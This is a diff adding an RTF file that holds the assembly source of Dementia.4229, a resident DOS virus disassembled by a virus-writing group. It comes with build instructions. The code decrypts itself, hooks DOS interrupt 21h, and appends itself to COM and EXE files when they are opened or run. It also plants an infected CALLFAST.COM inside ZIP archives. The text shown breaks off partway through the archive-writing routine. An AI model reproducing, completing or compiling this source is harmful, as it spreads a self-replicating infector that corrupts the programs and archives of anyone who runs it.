@@ -1,0 +1,1956 @@
+{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
+{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
+\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par comment *
+\par \tab \tab \tab      Dementia.4229
+\par \tab \tab \tab      Disassembly by
+\par \tab \tab \tab       Darkman/29A
+\par 
+\par Dementia.4229 is a 4229 bytes parasitic resident COM/EXE/ZIP virus. Infects
+\par files at close file, open file and load and/or execute program by appending
+\par the virus to the infected COM/EXE file and storing in the infected ZIP file
+\par 
+\par Dementia.4229 has an error handler, 16-bit exclusive OR (XOR) encryption in
+\par file and is using archive infection technique.
+\par 
+\par   To compile Dementia.4229 with Turbo Assembler v 4.0 type:
+\par     TASM /M DEMENTI.ASM
+\par     TLINK /x DEMENTI.OBJ
+\par     EXE2BIN DEMENTI.EXE DEMENTI.COM
+\par *
+\par 
+\par .model tiny
+\par .code
+\par 
+\par code_begin:
+\par \tab      call    delta_offset
+\par delta_offset:
+\par \tab      pop     si \tab \tab  ; Load SI from stack
+\par \tab      add     si,(crypt_begin-delta_offset-02h)
+\par \tab      mov     di,si\tab \tab  ; DI = offset of code_end - 02h
+\par 
+\par \tab      std\tab \tab \tab  ; Set direction flag
+\par \tab      mov     cx,(crypt_begin-crypt_end-02h)/02h
+\par decrypt_key  equ     word ptr $+01h\tab  ; Decryption key
+\par \tab      mov     dx,00h\tab \tab  ; DX = decryption key
+\par 
+\par \tab      push    cs cs\tab \tab  ; Save segments at stack
+\par \tab      pop     ds es\tab \tab  ; Load segments from stack (CS)
+\par decrypt_loop:
+\par \tab      lodsw\tab \tab \tab  ; AX = word of encrypted code
+\par \tab      xor     ax,dx\tab \tab  ; Decrypt two bytes
+\par \tab      stosw\tab \tab \tab  ; Store two plain bytes
+\par 
+\par \tab      jmp     crypt_end
+\par 
+\par \tab      nop
+\par \tab      nop
+\par crypt_end:
+\par \tab      loop    decrypt_loop
+\par 
+\par \tab      cld\tab \tab \tab  ; Clear direction flag
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      sub     si,(crypt_end-code_begin)
+\par \tab      nop
+\par \tab      mov     cl,04h\tab \tab  ; Divide by paragraphs
+\par \tab      shr     si,cl\tab \tab  ; SI = offset of crypt_end in para...
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,si\tab \tab  ; Add code segment to delta offset...
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par 
+\par \tab      lea     ax,virus_begin\tab  ; AX = offset of virus_begin
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par 
+\par \tab      retf\tab \tab \tab  ; Return far!
+\par virus_begin:
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      pop     ax \tab \tab  ; Load AX from stack (CS)
+\par \tab      mov     [code_seg_],ax\tab  ; Store code segment
+\par 
+\par \tab      mov     bx,1492h\tab \tab  ; Dementia.4229 function
+\par \tab      call    close_file
+\par \tab      cmp     bx,1776h\tab \tab  ; Already resident?
+\par \tab      je      virus_exit \tab  ; Equal? Jump to virus_exit
+\par 
+\par \tab      call    install
+\par virus_exit:
+\par \tab      mov     ah,[com_or_exe]\tab  ; AH = COM or EXE executable?
+\par \tab      cmp     ah,00h\tab \tab  ; COM executable?
+\par \tab      nop
+\par \tab      je      vir_com_exit\tab  ; Equal? Jump to vir_com_exit
+\par 
+\par \tab      mov     ax,[code_seg_]\tab  ; AX = code segment
+\par \tab      mov     bx,[initial_cs]\tab  ; AX = initial CS relative to star...
+\par \tab      sub     ax,bx\tab \tab  ; Subtract initial CS relative to ...
+\par \tab      mov     dx,ax\tab \tab  ; DX = segment of PSP for current ...
+\par 
+\par \tab      mov     bx,[code_seg]\tab  ; BX = original code segment
+\par \tab      add     ax,bx\tab \tab  ; Add original code segment to seg...
+\par \tab      mov     [code_seg],ax\tab  ; Store original code segment
+\par 
+\par \tab      xchg    ax,dx\tab \tab  ; AX = segment of current PSP proc...
+\par 
+\par \tab      cli\tab \tab \tab  ; Clear interrupt-enable flag
+\par \tab      mov     bx,[stack_seg]\tab  ; BX = original stack segment
+\par \tab      add     ax,bx\tab \tab  ; Add original stack segment to se...
+\par \tab      mov     ss,ax\tab \tab  ; SS = original stack segment
+\par 
+\par \tab      mov     ax,[stack_ptr]\tab  ; AX = original stack pointer
+\par \tab      mov     sp,ax\tab \tab  ; SP =    "       "      "
+\par \tab      sti\tab \tab \tab  ; Set interrupt-enable flag
+\par 
+\par \tab      mov     ah,62h\tab \tab  ; Get current PSP address
+\par \tab      int     21h
+\par \tab      mov     ds,bx\tab \tab  ; DS = segment of PSP for current ...
+\par \tab      mov     es,bx\tab \tab  ; ES = segment of PSP for current ...
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      xor     bx,bx\tab \tab  ; Zero BX
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par 
+\par \tab      jmp     dword ptr cs:[instruct_ptr]
+\par vir_com_exit:
+\par \tab      mov     di,100h\tab \tab  ; DI = offset of beginning of code
+\par \tab      lea     si,origin_code\tab  ; SI = offset of origin_code
+\par \tab      nop
+\par \tab      movsw\tab \tab \tab  ; Move the original code to beginning
+\par \tab      movsb\tab \tab \tab  ;  "    "     "      "   "      "
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par 
+\par \tab      mov     ax,100h\tab \tab  ; AX = offset of beginning of code
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      xor     bx,bx\tab \tab  ; Zero BX
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (ES)
+\par 
+\par \tab      retf\tab \tab \tab  ; Return far!
+\par 
+\par upcase_char  proc    near\tab \tab  ; Upcase character
+\par \tab      cmp     al,'a'              ; Lowcase character?
+\par \tab      jl      dont_upcase\tab  ; Less? Jump to dont_upcase
+\par \tab      cmp     al,'z'              ; Lowcase character?
+\par \tab      jg      dont_upcase\tab  ; Greater? Jump to dont_upcase
+\par 
+\par \tab      sub     al,20h\tab \tab  ; Upcase character
+\par dont_upcase:
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par int21_virus  proc    near\tab \tab  ; Interrupt 21h of Dementia.4229
+\par \tab      pushf\tab \tab \tab  ; Save flags at stack
+\par \tab      cld\tab \tab \tab  ; Clear direction flag
+\par 
+\par \tab      cmp     ah,3eh\tab \tab  ; Close file?
+\par \tab      jne     tst_open_fil\tab  ; Not equal? Jump to tst_open_fil
+\par 
+\par \tab      cmp     bx,1492h\tab \tab  ; Dementia.4229 function?
+\par \tab      jne     tst_open_fil\tab  ; Not equal? Jump to tst_open_fil
+\par 
+\par \tab      mov     bx,1776h\tab \tab  ; Already resident
+\par 
+\par \tab      popf\tab \tab \tab  ; Load flags from stack
+\par 
+\par \tab      iret\tab \tab \tab  ; Interrupt return!
+\par tst_open_fil:
+\par \tab      cmp     ah,3dh\tab \tab  ; Open file
+\par \tab      jne     tst_load_and\tab  ; Not equal? Jump to tst_load_and
+\par 
+\par \tab      cmp     al,0ffh\tab \tab  ; Dementia.4229 function
+\par \tab      je      dementia_fun\tab  ; Equal? Jump to dementia_fun
+\par 
+\par \tab      push    ax si\tab \tab  ; Save registers at stack
+\par \tab      mov     si,dx\tab \tab  ; SI = offset of filename
+\par find_dot:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of filename
+\par \tab      cmp     al,00h\tab \tab  ; End of filename?
+\par \tab      je      open_fi_exit\tab  ; Equal? Jump to open_fi_exit
+\par 
+\par \tab      cmp     al,'.'              ; Found the dot in the filename
+\par \tab      jne     find_dot\tab \tab  ; Not equal? Jump to find_dot
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'C'              ; COM executable?
+\par \tab      jne     tst_exe_exec\tab  ; Not equal? Jump to tst_exe_exec
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'O'              ; COM executable?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'M'              ; COM executable?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      call    inf_com_exe
+\par 
+\par \tab      jmp     open_fi_exit
+\par 
+\par \tab      nop
+\par \tab      nop
+\par tst_exe_exec:
+\par \tab      cmp     al,'E'              ; EXE executable?
+\par \tab      jne     tst_zip_arch\tab  ; Not equal? Jump to tst_zip_arch
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'X'              ; EXE executable?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'E'              ; EXE executable?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      call    inf_com_exe
+\par 
+\par \tab      jmp     open_fi_exit
+\par 
+\par \tab      nop
+\par \tab      nop
+\par tst_zip_arch:
+\par \tab      cmp     al,'Z'              ; ZIP archive?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'I'              ; ZIP archive?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of extension
+\par \tab      call    upcase_char
+\par \tab      cmp     al,'P'              ; ZIP archive?
+\par \tab      jne     open_fi_exit\tab  ; Not equal? Jump to open_fi_exit
+\par 
+\par \tab      call    infect_zip
+\par 
+\par \tab      jmp     open_fi_exit
+\par 
+\par \tab      nop
+\par \tab      nop
+\par open_fi_exit:
+\par \tab      pop     si ax\tab \tab  ; Load registers from stack
+\par 
+\par \tab      jmp     tst_load_and
+\par 
+\par \tab      nop
+\par \tab      nop
+\par dementia_fun:
+\par \tab      mov     al,02h\tab \tab  ; Dementia.4229 function
+\par tst_load_and:
+\par \tab      cmp     ah,4bh\tab \tab  ; Load and/or execute program?
+\par \tab      jne     int21_exit \tab  ; Not equal? Jump to int21_exit
+\par 
+\par \tab      call    inf_com_exe
+\par int21_exit:
+\par \tab      popf\tab \tab \tab  ; Load flags from stack
+\par 
+\par \tab      jmp     cs:[int21_addr]
+\par \tab      endp
+\par 
+\par install      proc    near\tab \tab  ; Allocate memory, move virus to t...
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par 
+\par \tab      mov     ah,52h\tab \tab  ; Get list of lists
+\par \tab      int     21h
+\par 
+\par \tab      mov     ax,es:[bx-02h]\tab  ; AX = segment of first memory con...
+\par next_mcb:
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of current memory c...
+\par 
+\par \tab      mov     al,ds:[00h]\tab  ; AL = block type
+\par \tab      cmp     al,'Z'              ; Last block in chain?
+\par \tab      je      allocate_mem\tab  ; Equal? Jump to allocate_mem
+\par 
+\par \tab      mov     ax,ds\tab \tab  ; AX = segment of current memory c...
+\par \tab      mov     bx,ds:[03h]\tab  ; BX = size of memory block in par...
+\par \tab      add     ax,bx\tab \tab  ; Add size of memory block in para...
+\par \tab      inc     ax \tab \tab  ; AX = segment of next memory cont...
+\par 
+\par \tab      jmp     next_mcb
+\par allocate_mem:
+\par \tab      mov     bx,ds:[03h]\tab  ; BX = size of memory block in par...
+\par \tab      sub     bx,(code_end-code_begin+0fh)/10h*02h
+\par \tab      mov     ds:[03h],bx\tab  ; Store new size of memory control...
+\par 
+\par \tab      mov     ax,ds\tab \tab  ; AX = segment of last memory cont...
+\par \tab      add     ax,bx\tab \tab  ; Add new size of memory block in ...
+\par \tab      inc     ax \tab \tab  ; AX = segment of virus
+\par \tab      mov     es,ax\tab \tab  ; ES =    "    "    "
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      mov     cx,(code_end-code_begin)
+\par \tab      rep     movsb\tab \tab  ; Move virus to top of memory
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par 
+\par \tab      lea     ax,install_\tab  ; AX = offset of install_
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par 
+\par \tab      retf\tab \tab \tab  ; Return far!
+\par install_:
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      mov     ax,3521h\tab \tab  ; Get interrupt vector 21h
+\par \tab      int     21h
+\par \tab      mov     word ptr [int21_addr+02h],es
+\par \tab      mov     word ptr [int21_addr],bx
+\par 
+\par \tab      lea     dx,int21_virus\tab  ; DX = offset of int21_virus
+\par \tab      mov     ax,2521h\tab \tab  ; Set interrupt vector 21h
+\par \tab      int     21h
+\par 
+\par \tab      pop     es \tab \tab  ; Load ES from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par inf_com_exe  proc    near\tab \tab  ; Infect COM/EXE file
+\par \tab      push    bp \tab \tab  ; Save BP at stack
+\par \tab      mov     bp,sp\tab \tab  ; BP = stack pointer
+\par \tab      sub     sp,06h\tab \tab  ; Correct stack pointer
+\par 
+\par \tab      push    ax bx cx dx si di ds es
+\par 
+\par \tab      call    int24_store
+\par 
+\par \tab      call    open_file
+\par \tab      jc      com_exe_exit\tab  ; Error? Jump to com_exe_exit
+\par 
+\par \tab      call    load_info
+\par \tab      and     cx,0000000000011111b
+\par \tab      cmp     cx,0000000000000001b
+\par \tab      je      call_close \tab  ; Already infected? Jump to call_c...
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      mov     cx,20h\tab \tab  ; Read thirty-two bytes
+\par \tab      call    read_file
+\par 
+\par \tab      mov     ax,ds:[00h]\tab  ; AX = EXE signature
+\par \tab      cmp     ax,'MZ'             ; Found EXE signature?
+\par \tab      je      call_infect\tab  ; Equal? Jump to call_infect
+\par \tab      cmp     ax,'ZM'             ; Found EXE signature?
+\par \tab      je      call_infect\tab  ; Equal? Jump to call_infect
+\par 
+\par \tab      call    infect_com
+\par 
+\par \tab      jmp     call_mark
+\par 
+\par \tab      nop
+\par \tab      nop
+\par call_infect:
+\par \tab      call    infect_exe
+\par call_mark:
+\par \tab      call    infect_mark
+\par call_close:
+\par \tab      call    close_file
+\par com_exe_exit:
+\par \tab      call    int24_load
+\par 
+\par \tab      pop     es ds di si dx cx bx ax
+\par 
+\par \tab      mov     sp,bp\tab \tab  ; SP = stack pointer
+\par 
+\par \tab      pop     bp \tab \tab  ; Load BP from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par infect_zip   proc    near\tab \tab  ; Infect ZIP archive
+\par \tab      push    bp \tab \tab  ; Save BP at stack
+\par \tab      mov     bp,sp\tab \tab  ; BP = stack pointer
+\par \tab      sub     sp,28h\tab \tab  ; Correct stack pointer
+\par 
+\par \tab      push    ax bx cx dx si di ds es
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Didn't found file
+\par \tab      mov     [bp-0eh],ax\tab  ; Store didn't found CALLFAST.COM
+\par \tab      mov     [bp-10h],ax\tab  ;   "     "      "   REQUEST.IVA
+\par \tab      mov     [bp-12h],ax\tab  ;   "     "      "   RECEIPT.IVA
+\par 
+\par \tab      call    int24_store
+\par 
+\par \tab      push    dx ds\tab \tab  ; Save registers at stack
+\par \tab      lea     dx,temp_file\tab  ; DX = offset of temp_file
+\par \tab      nop
+\par \tab      call    create_file
+\par \tab      mov     [bp-0ah],ax\tab  ; Store file handle of !#TEMP#!
+\par \tab      pop     ds dx\tab \tab  ; Load registers from stack
+\par 
+\par \tab      call    open_file
+\par \tab      jnc     load_info_ \tab  ; No error? Jump to load_info_
+\par 
+\par \tab      jmp     inf_zip_exit
+\par load_info_:
+\par \tab      mov     [bp-08h],ax\tab  ; Store file handle of ZIP file
+\par 
+\par \tab      call    load_info
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par next_lfh_sig:
+\par \tab      mov     cx,04h\tab \tab  ; Read four bytes
+\par \tab      call    read_file
+\par 
+\par \tab      mov     ax,ds:[00h]\tab  ; AX = low-order word of file head...
+\par \tab      cmp     ax,'KP'             ; Found low-order word of file ha...?
+\par \tab      je      test_dir_sig\tab  ; Equal? Jump to test_dir_sig
+\par 
+\par \tab      jmp     call_mark_
+\par test_dir_sig:
+\par \tab      mov     ax,ds:[02h]\tab  ; AX = high-order word of file hea...
+\par \tab      cmp     ax,201h\tab \tab  ; Found high-order word of central...
+\par \tab      jne     read_lfh\tab \tab  ; Not equal? Jump to read_lfh
+\par 
+\par \tab      jmp     zero_cdh_num
+\par read_lfh:
+\par \tab      mov     cx,1ah\tab \tab  ; Read twenty-six bytes
+\par \tab      call    read_file
+\par 
+\par \tab      mov     cx,ds:[16h]\tab  ; CX = filename length
+\par \tab      mov     dx,20h\tab \tab  ; DI = offset of filename
+\par \tab      call    read_file_
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     es \tab \tab  ; Load ES from stack (CS)
+\par 
+\par \tab      lea     di,request_iva\tab  ; DI = offset of request_iva
+\par \tab      nop
+\par \tab      mov     si,20h\tab \tab  ; SI = offset of filename
+\par request_loop:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of filename
+\par \tab      mov     ah,es:[di] \tab  ; AH = byte of request_iva
+\par 
+\par \tab      inc     di \tab \tab  ; Increase index register
+\par 
+\par \tab      cmp     ah,00h\tab \tab  ; End of filename?
+\par \tab      je      found_reques\tab  ; Equal? Jump to found_reques
+\par 
+\par \tab      cmp     ah,al\tab \tab  ; Byte of filename equal to byte o...
+\par \tab      jne     find_callfas\tab  ; Not equal? Jump to find_callfas
+\par 
+\par \tab      jmp     request_loop
+\par found_reques:
+\par \tab      mov     ax,01h\tab \tab  ; Found REQUEST.IVA
+\par \tab      mov     [bp-10h],ax\tab  ; Store found REQUEST.IVA
+\par 
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      call    set_pos_cfp
+\par \tab      mov     [bp-24h],ax\tab  ; AX = low-order word of extra field
+\par \tab      mov     [bp-22h],dx\tab  ; DX = high-order word of extra field
+\par find_callfas:
+\par \tab      lea     di,callfast_com\tab  ; DI = offset of callfast_com
+\par \tab      nop
+\par \tab      mov     si,20h\tab \tab  ; SI = offset of filename
+\par callfas_loop:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of filename
+\par \tab      mov     ah,es:[di] \tab  ; AH = byte of callfast_com
+\par 
+\par \tab      inc     di \tab \tab  ; Increase index register
+\par 
+\par \tab      cmp     ah,00h\tab \tab  ; End of filename?
+\par \tab      je      found_callfa\tab  ; Equal? Jump to found_callfa
+\par 
+\par \tab      cmp     ah,al\tab \tab  ; Byte of filename equal to byte o...
+\par \tab      jne     find_receipt\tab  ; Not equal? Jump to find_receipt
+\par 
+\par \tab      jmp     callfas_loop
+\par found_callfa:
+\par \tab      mov     ax,01h\tab \tab  ; Found CALLFAST.COM
+\par \tab      mov     [bp-0eh],ax\tab  ; Store found CALLFAST.COM
+\par find_receipt:
+\par \tab      lea     di,receipt_iva\tab  ; DI = offset of receipt_iva
+\par \tab      nop
+\par \tab      mov     si,20h\tab \tab  ; SI = offset of filename
+\par receipt_loop:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of filename
+\par \tab      mov     ah,es:[di] \tab  ; AH = byte of receipt_iva
+\par 
+\par \tab      inc     di \tab \tab  ; Increase index register
+\par 
+\par \tab      cmp     ah,00h\tab \tab  ; End of filename?
+\par \tab      je      found_receip\tab  ; Equal? Jump to found_receip
+\par 
+\par \tab      cmp     ah,al\tab \tab  ; Byte of filename equal to byte o...
+\par \tab      jne     calc_lfh_ptr\tab  ; Not equal? Jump to calc_lfh_ptr
+\par 
+\par \tab      jmp     receipt_loop
+\par found_receip:
+\par \tab      mov     ax,01h\tab \tab  ; Found RECEIPT.IVA
+\par \tab      mov     [bp-12h],ax\tab  ; Store found RECEIPT.IVA
+\par calc_lfh_ptr:
+\par \tab      mov     dx,ds:[0eh]\tab  ; DX = low-order word of compresse...
+\par \tab      mov     cx,ds:[10h]\tab  ; CX = high-order word of compress...
+\par \tab      mov     ax,ds:[18h]\tab  ; AX = extra field length
+\par \tab      add     dx,ax\tab \tab  ; Add extra field length to compre...
+\par \tab      adc     cx,00h\tab \tab  ; Convert to 32-bit
+\par 
+\par \tab      call    set_pos_cfp
+\par 
+\par \tab      jmp     next_lfh_sig
+\par zero_cdh_num:
+\par \tab      xor     ax,ax\tab \tab  ; No central directory file header...
+\par \tab      mov     [bp-0ch],ax\tab  ; Store no central directory file ...
+\par copy_cds:
+\par \tab      mov     ax,[bp-0ch]\tab  ; AX = number of central directory...
+\par \tab      inc     ax \tab \tab  ; Increase number of central direc...
+\par \tab      mov     [bp-0ch],ax\tab  ; Store number of central director...
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      mov     cx,2ah\tab \tab  ; Read forty-two bytes
+\par \tab      call    read_file
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     cx,ds:[18h]\tab  ; CX = filename length
+\par \tab      mov     bx,ds:[1ah]\tab  ; BX = extra field length
+\par \tab      add     cx,bx\tab \tab  ; Add extra field length to filena...
+\par \tab      mov     bx,ds:[1ch]\tab  ; BX = file comment length
+\par \tab      add     cx,bx\tab \tab  ; CX = number of bytes to read
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     cx,04h\tab \tab  ; Read four bytes
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     ax,ds:[00h]\tab  ; AX = low-order word of end of ce...
+\par \tab      cmp     ax,'KP'             ; Found low-order word of end of ...?
+\par \tab      je      test_eoc_sig\tab  ; Equal? Jump to test_eoc_sig
+\par 
+\par \tab      jmp     call_mark_
+\par test_eoc_sig:
+\par \tab      mov     ax,ds:[02h]\tab  ; AX = high-order word of end of c...
+\par \tab      cmp     ax,605h\tab \tab  ; Found high-order word of end of ...
+\par \tab      je      copy_eocds \tab  ; Equal? Jump to read_oecds
+\par 
+\par \tab      jmp     copy_cds
+\par copy_eocds:
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      mov     cx,12h\tab \tab  ; Read eightteen bytes
+\par \tab      call    read_file
+\par 
+\par \tab      mov     ax,ds:[0ch]\tab  ; AX = low-order word of offset of...
+\par \tab      mov     [bp-18h],ax\tab  ; Store low-order word of offset o...
+\par \tab      mov     ax,ds:[0eh]\tab  ; AX = high-order word of offset o...
+\par \tab      mov     [bp-16h],ax\tab  ; Store high-order word of offset ...
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     cx,ds:[10h]\tab  ; CX = zipfile comment length
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      call    read_file_
+\par 
+\par \tab      mov     bx,[bp-0ah]\tab  ; BX = file handle of !#TEMP#!
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     ax,[bp-10h]\tab  ; AX = found REQUEST.IVA
+\par \tab      or      ax,ax\tab \tab  ; Didn't found REQUEST.IVA
+\par \tab      jz      test_callfas\tab  ; Zero? Jump to test_callfas
+\par 
+\par \tab      jmp     test_receipt
+\par test_callfas:
+\par \tab      mov     ax,[bp-0eh]\tab  ; AX = found CALLFAST.COM
+\par \tab      or      ax,ax\tab \tab  ; Didn't found CALLFAST.COM
+\par \tab      jz      create_file_\tab  ; Zero? Jump to create_file_
+\par 
+\par \tab      jmp     call_mark_
+\par create_file_:
+\par \tab      lea     dx,callfast_com\tab  ; DX = offset of callfast_com
+\par \tab      nop
+\par \tab      call    create_file
+\par \tab      mov     [bp-14h],ax\tab  ; Store file handle of CALLFAST.COM
+\par \tab      mov     bx,[bp-14h]\tab  ; BX = file handle of CALLFAST.COM
+\par 
+\par \tab      mov     cx,(file_end-file_begin)
+\par \tab      nop
+\par \tab      lea     dx,file_begin\tab  ; DX = offset of file_begin
+\par \tab      nop
+\par \tab      call    write_file_
+\par 
+\par \tab      call    close_file
+\par 
+\par \tab      mov     ax,01h\tab \tab  ; Don't test filesize
+\par \tab      mov     [tst_filesize],ax\tab  ; Store don't test filesize
+\par 
+\par \tab      lea     dx,callfast_com\tab  ; DX = offset of callfast_com
+\par \tab      nop
+\par \tab      call    inf_com_exe
+\par 
+\par \tab      xor     ax,ax\tab \tab  ; Test filesize
+\par \tab      mov     [tst_filesize],ax\tab  ; Store test filesize
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     es \tab \tab  ; Load ES from stack (CS)
+\par 
+\par \tab      lea     si,callfast_com\tab  ; SI = offset of callfast_com
+\par \tab      nop
+\par \tab      lea     di,filename\tab  ; DI = offset of filename
+\par \tab      nop
+\par \tab      mov     cx,0dh\tab \tab  ; Move thirteen bytes
+\par \tab      rep     movsb\tab \tab  ; Move CALLFAST.COM to filename
+\par open_filenam:
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      nop
+\par \tab      call    open_file
+\par 
+\par \tab      call    set_pos_eof
+\par \tab      mov     [bp-1ch],ax\tab  ; Store low-order word of filesize
+\par \tab      mov     [bp-1ah],dx\tab  ; Store high-order word of filesize
+\par 
+\par \tab      call    calc_crc32
+\par \tab      mov     [bp-20h],ax\tab  ; Store low-order word of CRC-32 c...
+\par \tab      mov     [bp-1eh],dx\tab  ; Store high-order word of CRC-32 ...
+\par 
+\par \tab      mov     bx,[bp-08h]\tab  ; BX = file handle of ZIP file
+\par \tab      mov     cx,[bp-16h]\tab  ; CX = high-order word of offset o...
+\par \tab      mov     dx,[bp-18h]\tab  ; DX = low-order word of offset of...
+\par \tab      call    set_pos_sof_
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      mov     ax,'KP'             ; AX = low-order word of local hea...
+\par \tab      mov     ds:[00h],ax\tab  ; Store low-order word of local he...
+\par \tab      mov     ax,403h\tab \tab  ; AX = high-order word of local hea...
+\par \tab      mov     ds:[02h],ax\tab  ; Store high-order word of local he...
+\par \tab      mov     ax,0ah\tab \tab  ; AX = version needed to extract (v...
+\par \tab      mov     ds:[04h],ax\tab  ; Store version needed to extract (...
+\par \tab      xor     ax,ax\tab \tab  ; AX = general purpose bit flag and...
+\par \tab      mov     ds:[06h],ax\tab  ; Store general purpose bit flag
+\par \tab      mov     ds:[08h],ax\tab  ; Store compression method (the fil...
+\par \tab      mov     ax,3021h\tab \tab  ; AX = last modified file time
+\par \tab      mov     ds:[0ah],ax\tab  ; Store last modified file time
+\par \tab      mov     ax,1ae1h\tab \tab  ; AX = last modified file date
+\par \tab      mov     ds:[0ch],ax\tab  ; Store last modified file date
+\par \tab      mov     ax,[bp-20h]\tab  ; AX = low-order word of CRC-32 ch...
+\par \tab      mov     ds:[0eh],ax\tab  ; Store low-order word of CRC-32 c...
+\par \tab      mov     ax,[bp-1eh]\tab  ; AX = high-order word of CRC-32 c...
+\par \tab      mov     ds:[10h],ax\tab  ; Store high-order word of CRC-32 ...
